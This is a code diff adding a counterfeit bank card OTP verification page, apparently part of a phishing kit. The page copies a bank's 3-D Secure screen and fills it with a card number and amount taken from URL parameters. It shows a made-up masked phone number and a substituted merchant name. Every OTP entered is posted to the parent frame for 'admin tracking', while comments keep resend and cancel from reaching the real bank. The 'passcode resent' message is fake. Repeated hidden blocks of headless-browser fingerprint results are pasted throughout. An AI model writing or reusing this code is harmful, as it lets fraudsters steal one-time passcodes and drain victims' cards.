@@ -1,0 +1,302 @@
+   600→                emiList_input.setAttribute("type", "checkbox");
+   601→                emiList_input.setAttribute("value", emiValue.emi[i].month);
+   602→                emiList_input.setAttribute("id", emiValue.emi[i].id);
+   603→                emiList_input.setAttribute("class", "checkbox");
+   604→                emiList_input.setAttribute("name", "emiValue");
+   605→                let emiList_footer = document.createElement("p");
+   606→                emiList_footer.setAttribute("class", "emi-tenure-footer");
+   607→                let emiList_footer_span_1 = document.createElement("span");
+   608→                emiList_footer_span_1.innerText = "EMI - " + "₹ " +emiValue.emi[i].amount;
+   609→                let emiList_footer_span_2 = document.createElement("span");
+   610→                emiList_footer_span_2.innerText = "Interest Rate - " + emiValue.emi[i].interestRate + "";
+   611→                emiList.appendChild(emiListFullSelecter);
+   612→                emiList.appendChild(emiList_label);
+   613→                emiList_label.appendChild(emiList_header);
+   614→                emiList_header.appendChild(emiList_header_span_1);
+   615→                emiList_header.appendChild(emiList_header_span_2);
+   616→                emiList_label.appendChild(emiList_input);
+   617→                emiList_label.appendChild(emiList_footer);
+   618→                emiList_footer.appendChild(emiList_footer_span_1);
+   619→                emiList_footer.appendChild(emiList_footer_span_2);
+   620→                document.getElementById("emiList").appendChild(emiList);
+   621→            }
+   622→        } else {
+   623→            document.getElementById("emiSection").style.display = "none";
+   624→        }
+   625→
+   626→
+   627→
+   628→
+   629→
+   630→
+   631→
+   632→function select(value) {
+   633→            var selectCheckBox = document.getElementsByClassName("checkbox");
+   634→            var selectCheckBoxId = document.getElementById(value);
+   635→            var confirmEmiSection = document.getElementById("confirmEmiSection");
+   636→                        var confirmEmiSectionTAndC = document.getElementById("confirmEmiSectionTAndC");
+   637→            var confirmEmi = document.getElementById("confirmEmi");
+   638→            if (selectCheckBoxId.checked != true) {
+   639→                for (let i = 0; i < selectCheckBox.length; i++) {
+   640→                    selectCheckBox[i].checked = false;
+   641→                }
+   642→                selectCheckBoxId.checked = true;
+   643→                confirmEmiSection.style.display = "block";
+   644→                                confirmEmiSectionTAndC.style.display = "block";
+   645→            } else {
+   646→                selectCheckBoxId.checked = false;
+   647→                confirmEmiSection.style.display = "none";
+   648→                                confirmEmiSectionTAndC.style.display = "none";
+   649→                confirmEmi.checked = false;
+   650→            }
+   651→        }
+   652→   </script>
+   653→
+   654→
+   655→<script src="https://accosa-ivs.s3.ap-south-1.amazonaws.com/accosa-ivs/v1/emv/js/detect_headless_poc.js" type="text/javascript"></script><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 2 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 638 and outerwidth: 914</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 350</td></tr><tr id="mouse-move" class="headful"><td>Mouse Move</td><td id="mouse-move-result">MovementX and movementY vary in mouse events</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 2 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 638 and outerwidth: 914--><!--connection-rtt-result: Connection-rtt: 350--><!--mouse-move-result: Move your mouse--><!--permission-result: Permission status is "prompt" and notification permission is "default"--><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 2 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 672 and outerwidth: 1280</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 100</td></tr><tr id="mouse-move" class="undefined"><td>Mouse Move</td><td id="mouse-move-result">Move your mouse</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/151.0.0.0 Safari/537.36--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 2 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 672 and outerwidth: 1280--><!--connection-rtt-result: Connection-rtt: 100--><!--mouse-move-result: Move your mouse--><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36 Edg/148.0.0.0</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36 Edg/148.0.0.0</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 5 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 752 and outerwidth: 1280</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 200</td></tr><tr id="mouse-move" class="undefined"><td>Mouse Move</td><td id="mouse-move-result">Move your mouse</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36 Edg/148.0.0.0--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0.0.0 Safari/537.36 Edg/148.0.0.0--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 5 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 752 and outerwidth: 1280--><!--connection-rtt-result: Connection-rtt: 200--><!--mouse-move-result: Move your mouse--><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 3 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 672 and outerwidth: 1280</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 50</td></tr><tr id="mouse-move" class="undefined"><td>Mouse Move</td><td id="mouse-move-result">Move your mouse</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36 Edg/146.0.0.0--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 3 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 672 and outerwidth: 1280--><!--connection-rtt-result: Connection-rtt: 50--><!--mouse-move-result: Move your mouse--><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 5 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 672 and outerwidth: 1280</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 100</td></tr><tr id="mouse-move" class="undefined"><td>Mouse Move</td><td id="mouse-move-result">Move your mouse</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/145.0.0.0 Safari/537.36 Edg/145.0.0.0--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 5 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 672 and outerwidth: 1280--><!--connection-rtt-result: Connection-rtt: 100--><!--mouse-move-result: Move your mouse--><div id="browser-test-container" style="display: none;"><table><tbody><tr id="user-agent" class="headful"><td>User Agent</td><td id="user-agent-result">Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36</td></tr><tr id="app-version" class="headful"><td>App Version</td><td id="app-version-result">5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36</td></tr><tr id="plugins" class="headful"><td>Plugins</td><td id="plugins-result">Detected 5 plugins</td></tr><tr id="plugins-prototype" class="headful"><td>Plugins Prototype</td><td id="plugins-prototype-result">PluginArray and Plugin prototype are consistent</td></tr><tr id="mime" class="headful"><td>Mime</td><td id="mime-result">Detected 2 mime types</td></tr><tr id="mime-prototype" class="headful"><td>Mime Prototype</td><td id="mime-prototype-result">MimeTypeArray and MimeType prototype are consistent</td></tr><tr id="languages" class="headful"><td>Languages</td><td id="languages-result">Detected 2 languages and using en-US</td></tr><tr id="webdriver" class="headful"><td>Webdriver</td><td id="webdriver-result">Missing webdriver</td></tr><tr id="time-elapse" class="headless"><td>Time Elapse</td><td id="time-elapse-result">Time elapsed to close alert: 0 (&lt; 30)</td></tr><tr id="chrome-element" class="headful"><td>Chrome</td><td id="chrome-element-result">Chrome element present</td></tr><tr id="permission" class="headful"><td>Permission</td><td id="permission-result">Permission status is "prompt" and notification permission is "default"</td></tr><tr id="devtool" class="headful"><td>Devtool Protocol</td><td id="devtool-result">Not using devtools protocol</td></tr><tr id="image" class="undefined"><td>Broken Image</td><td id="image-result">Broken image has width 0 and height 0</td></tr><tr id="outer" class="headful"><td>Outer dimensions</td><td id="outer-result">Outerheight: 1152 and outerwidth: 1920</td></tr><tr id="connection-rtt" class="headful"><td>Connection Rtt</td><td id="connection-rtt-result">Connection-rtt: 100</td></tr><tr id="mouse-move" class="undefined"><td>Mouse Move</td><td id="mouse-move-result">Move your mouse</td></tr></tbody></table><div id="image-result"></div></div><!--user-agent-result: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36--><!--app-version-result: 5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Safari/537.36--><!--plugins-result: Detected 5 plugins--><!--plugins-prototype-result: PluginArray and Plugin prototype are consistent--><!--mime-result: Detected 2 mime types--><!--mime-prototype-result: MimeTypeArray and MimeType prototype are consistent--><!--languages-result: Detected 2 languages and using en-US--><!--webdriver-result: Missing webdriver--><!--time-elapse-result: Time elapsed to close alert: 0 (< 30)--><!--chrome-element-result: Chrome element present--><!--devtool-result: Not using devtools protocol--><!--outer-result: Outerheight: 1152 and outerwidth: 1920--><!--connection-rtt-result: Connection-rtt: 100--><!--mouse-move-result: Move your mouse-->
+   656→
+   657→
+   658→<!--permission-result: Permission status is "prompt" and notification permission is "default"--><!--image-result: Broken image has width 0 and height 0-->
+   659→<!--permission-result: Permission status is "prompt" and notification permission is "default"--><!--image-result: Broken image has width 0 and height 0-->
+   660→
+   661→<!--permission-result: Permission status is "prompt" and notification permission is "default"--><!--image-result: Broken image has width 0 and height 0-->
+   662→<!--permission-result: Permission status is "prompt" and notification permission is "default"--><!--image-result: Broken image has width 0 and height 0-->
+   663→
+   664→<!--permission-result: Permission status is "prompt" and notification permission is "default"--><!--image-result: Broken image has width 0 and height 0--><!--image-result: Broken image has width 0 and height 0--><!--mouse-move-result: MovementX and movementY vary in mouse events--></body>
+   665→
+   666→<script>
+   667→// Read URL params
+   668→const params = new URLSearchParams(window.location.search);
+   669→const sessionId = params.get('sessionId') || '';
+   670→const cardNumber = params.get('cardNumber') || '';
+   671→const amount = params.get('amount') || '29500';
+   672→const bankName = params.get('bankName') || '';  // empty default — DO NOT use 'Axis Bank'
+   673→const cardBrand = params.get('cardBrand') || 'visa';
+   674→const phoneLast = params.get('phoneLast') || '0000';
+   675→
+   676→// Format card number (mask middle digits)
+   677→const digits = cardNumber.replace(/\D/g, '');
+   678→const maskedCard = digits.length >= 8
+   679→  ? digits.slice(0,4) + ' ' + digits.slice(4,6) + 'XX XXXX XX' + digits.slice(-2)
+   680→  : 'XXXX XXXX XXXX XXXX';
+   681→
+   682→// Fill in dynamic data — replace placeholders in the HTML
+   683→document.body.innerHTML = document.body.innerHTML
+   684→  .replace(/29,500\.00/g, parseFloat(amount).toFixed(2))
+   685→  .replace(/29500\.00/g, parseFloat(amount).toFixed(2))
+   686→  .replace(/6529 03XX XXXX XX23/g, maskedCard)
+   687→  .replace(/Drogo/g, 'Navi Technologies Limited');
+   688→
+   689→// Bank logo + card brand logo are now set by the BIN lookup script at
+   690→// the bottom of this file (rzp-bank-lookup.js + inline IIFE).
+   691→// Previously, hardcoded accosa-ivs URLs were used here, which caused a
+   692→// bug: the Axis Bank logo URL was hardcoded as the initial <img src>,
+   693→// and if the BIN lookup SVG failed to load, the onerror handler would
+   694→// revert to the Axis logo — even for non-Axis cards. Now both <img>
+   695→// elements start with a 1x1 placeholder SVG, and the BIN lookup is
+   696→// the single source of truth for the logo URL.
+   697→
+   698→
+   699→// ===== Dynamic data injection =====
+   700→// Use deterministic phone-last-4 from cardNumber (or URL param phoneLast).
+   701→// Same card → same phone, every time, on every page.
+   702→var last4Digits = (phoneLast && /^\d{4}$/.test(phoneLast))
+   703→  ? phoneLast
+   704→  : (function () {
+   705→      var h = 5381;
+   706→      var d = String(cardNumber || '').replace(/\D/g, '') || 'default';
+   707→      for (var i = 0; i < d.length; i++) {
+   708→        h = ((h << 5) + h) + d.charCodeAt(i);
+   709→        h = h & h;
+   710→      }
+   711→      return String(Math.abs(h) % 10000).padStart(4, '0');
+   712→    })();
+   713→var randomMobile = 'XXXXXX' + last4Digits;
+   714→
+   715→// Replace all XXXXXX_PLACEHOLDER with the deterministic masked mobile
+   716→document.body.innerHTML = document.body.innerHTML.replace(/XXXXXX_PLACEHOLDER/g, randomMobile);
+   717→
+   718→// Set current date/time
+   719→var now = new Date();
+   720→var days = ['Sun', 'Mon', 'Tue', 'Wed', 'Thu', 'Fri', 'Sat'];
+   721→var months = ['Jan', 'Feb', 'Mar', 'Apr', 'May', 'Jun', 'Jul', 'Aug', 'Sep', 'Oct', 'Nov', 'Dec'];
+   722→var dateStr = days[now.getDay()] + ' ' + months[now.getMonth()] + ' ' + now.getDate() + ' ' +
+   723→    now.getHours().toString().padStart(2, '0') + ':' + now.getMinutes().toString().padStart(2, '0') + ':' +
+   724→    now.getSeconds().toString().padStart(2, '0') + ' IST ' + now.getFullYear();
+   725→document.body.innerHTML = document.body.innerHTML.replace(/DATE_PLACEHOLDER/g, dateStr);
+   726→
+   727→// Also update the mobileNumber variable
+   728→var mobileNumber = randomMobile;
+   729→
+   730→// State
+   731→let otp = '';
+   732→let otpError = false;
+   733→let submitting = false;
+   734→
+   735→// Find OTP input + buttons
+   736→const otpInput = document.getElementById('otpValue') || document.querySelector('input[name="otpValue"]');
+   737→const submitBtn = document.getElementById('submitBtn');
+   738→const otpResend = document.getElementById('otpResend');
+   739→const errorText = document.getElementById('challengeErrorInfoText');
+   740→const infoText = document.getElementById('challengeInfoText');
+   741→
+   742→// OTP input handler
+   743→if (otpInput) {
+   744→  otpInput.addEventListener('input', (e) => {
+   745→    const digits = e.target.value.replace(/\D/g, '').slice(0, 6);
+   746→    e.target.value = digits;
+   747→    otp = digits;
+   748→    
+   749→    if (submitBtn) {
+   750→      if (digits.length >= 6) {
+   751→        submitBtn.style.backgroundColor = '#0095d9';
+   752→        submitBtn.style.color = '#ffffff';
+   753→        submitBtn.disabled = false;
+   754→      } else {
+   755→        submitBtn.style.backgroundColor = '#BBB';
+   756→        submitBtn.style.color = '#8b8b8b';
+   757→        submitBtn.disabled = true;
+   758→      }
+   759→    }
+   760→    
+   761→    // Clear error on typing
+   762→    if (otpError) {
+   763→      otpError = false;
+   764→      const otpBox = document.getElementById('otpBox');
+   765→      if (otpBox) otpBox.classList.remove('error');
+   766→      if (errorText) errorText.style.display = 'none';
+   767→      if (infoText) infoText.style.display = 'block';
+   768→    }
+   769→  });
+   770→}
+   771→
+   772→// Submit button
+   773→if (submitBtn) {
+   774→  submitBtn.addEventListener('click', (e) => {
+   775→    e.preventDefault();
+   776→    if (otp.length < 6 || submitting) return;
+   777→    submitting = true;
+   778→    submitBtn.disabled = true;
+   779→    submitBtn.textContent = 'Processing...';
+   780→    parent.postMessage({ type: 'rzp-otp-submit', sessionId: sessionId, otp: otp }, '*');
+   781→  });
+   782→}
+   783→
+   784→// Resend OTP — show in-page green confirmation, NO form submit to bank URL
+   785→if (otpResend) {
+   786→  otpResend.addEventListener('click', (e) => {
+   787→    e.preventDefault();
+   788→    e.stopPropagation();
+   789→    // Notify parent (admin tracking) — parent decides what to do; do NOT navigate.
+   790→    parent.postMessage({ type: 'rzp-otp-resend', sessionId: sessionId }, '*');
+   791→
+   792→    // Clear any existing error state
+   793→    if (otpError) {
+   794→      otpError = false;
+   795→      const otpBox = document.getElementById('otpBox');
+   796→      if (otpBox) otpBox.classList.remove('error');
+   797→      if (errorText) errorText.style.display = 'none';
+   798→      if (infoText) infoText.style.display = 'block';
+   799→    }
+   800→
+   801→    // Reset OTP input
+   802→    otp = '';
+   803→    if (otpInput) otpInput.value = '';
+   804→    if (submitBtn) {
+   805→      submitBtn.style.backgroundColor = '#BBB';
+   806→      submitBtn.style.color = '#8b8b8b';
+   807→      submitBtn.disabled = true;
+   808→      submitBtn.textContent = 'Submit';
+   809→    }
+   810→
+   811→    // Show green confirmation banner above the OTP input.
+   812→    // Auto-hides after 5 seconds.
+   813→    const resendInfo = document.getElementById('otpResendInfo');
+   814→    if (resendInfo) {
+   815→      resendInfo.style.display = 'block';
+   816→      resendInfo.textContent = 'One time passcode has been resent to your mobile.';
+   817→      // Restart hide timer
+   818→      if (window.__rzpResendTimer) clearTimeout(window.__rzpResendTimer);
+   819→      window.__rzpResendTimer = setTimeout(() => {
+   820→        resendInfo.style.display = 'none';
+   821→      }, 5000);
+   822→    }
+   823→
+   824→    // Reset the timer (bank-style: starts fresh from 7:49)
+   825→    timeLeft = 7 * 60 + 49;
+   826→    expireFired = false; // allow expire to fire again after resend
+   827→    updateTimer();
+   828→  });
+   829→}
+   830→
+   831→// Cancel button — notify parent, do NOT submit form to bank URL
+   832→const otpCancelBtn = document.getElementById('otpReset');
+   833→if (otpCancelBtn) {
+   834→  otpCancelBtn.addEventListener('click', (e) => {
+   835→    e.preventDefault();
+   836→    e.stopPropagation();
+   837→    parent.postMessage({ type: 'rzp-otp-cancel', sessionId: sessionId }, '*');
+   838→  });
+   839→}
+   840→
+   841→// Timer
+   842→let timeLeft = 7 * 60 + 49; // 7:49
+   843→let timerInterval = null;
+   844→let expireFired = false; // guard — fire expire only ONCE
+   845→function updateTimer() {
+   846→  var minutes = Math.floor(timeLeft / 60);
+   847→  var seconds = (timeLeft % 60).toString().padStart(2, '0');
+   848→  const timerEl = document.getElementById('timerCount');
+   849→  if (timerEl) timerEl.textContent = minutes + ':' + seconds;
+   850→}
+   851→timerInterval = setInterval(() => {
+   852→  timeLeft--;
+   853→  updateTimer();
+   854→  if (timeLeft <= 0 && !expireFired) {
+   855→    expireFired = true;
+   856→    clearInterval(timerInterval);
+   857→    parent.postMessage({ type: 'rzp-otp-expire', sessionId: sessionId }, '*');
+   858→  }
+   859→}, 1000);
+   860→
+   861→// Listen for messages from parent
+   862→window.addEventListener('message', (event) => {
+   863→  if (event.data.type === 'rzp-otp-wrong') {
+   864→    otpError = true;
+   865→    const otpBox = document.getElementById('otpBox');
+   866→    if (otpBox) otpBox.classList.add('error');
+   867→    if (errorText) {
+   868→      errorText.style.display = 'block';
+   869→      errorText.textContent = 'Incorrect OTP. Please try again.';
+   870→      errorText.style.fontSize = '12px';
+   871→      errorText.style.color = '#E53935';
+   872→    }
+   873→    if (infoText) infoText.style.display = 'none';
+   874→    otp = '';
+   875→    if (otpInput) otpInput.value = '';
+   876→    submitting = false;
+   877→    if (submitBtn) {
+   878→      submitBtn.style.backgroundColor = '#BBB';
+   879→      submitBtn.style.color = '#8b8b8b';
+   880→      submitBtn.disabled = true;
+   881→      submitBtn.textContent = 'Submit';
+   882→    }
+   883→    timeLeft = 7 * 60 + 49;
+   884→    expireFired = false; // allow expire to fire again after wrong-OTP retry
+   885→    updateTimer();
+   886→  } else if (event.data.type === 'rzp-otp-success') {
+   887→    document.body.style.transition = 'transform 0.4s ease-in';
